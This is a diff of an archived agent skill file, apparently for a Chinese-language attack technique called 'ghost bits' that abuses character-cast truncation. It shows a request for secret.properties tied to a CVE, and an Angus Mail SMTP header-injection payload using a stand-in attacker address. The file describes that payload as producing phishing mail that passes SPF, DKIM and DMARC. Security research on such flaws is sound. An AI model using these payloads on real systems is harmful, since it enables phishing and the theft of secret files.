@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/ghost-bits-cast-attack/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/ghost-bits-cast-attack/SKILL.md on 2026-10-21 -->
+
 ---
 name: ghost-bits-cast-attack
 description: >-
@@ -20,6 +22,9 @@ description: >-
 version: 1.0.0
 
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/ghost-bits-cast-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/ghost-bits-cast-attack/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/ghost-bits-cast-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/ghost-bits-cast-attack/…')`，不要相对 `references/legacy/` 解析。
 
@@ -124,7 +129,7 @@ GET /resources/阮严灵丰丰甲来/secret.properties  # CVE-2025-41242
 ### 6. Angus Mail SMTP 注入（A 族）
 
 ```
-From: <EMAIL-REDACTED>瘍瘊Subject: Reset瘍瘊To: <EMAIL-REDACTED>瘍瘊瘍瘊Your code is 1234
+From: hacker@evil.com瘍瘊Subject: Reset瘍瘊To: victim@org.com瘍瘊瘍瘊Your code is 1234
 ```
 `瘍瘊` = `\r\n`，邮件五行头+体 → 高保真钓鱼（SPF/DKIM/DMARC 全过）。
 
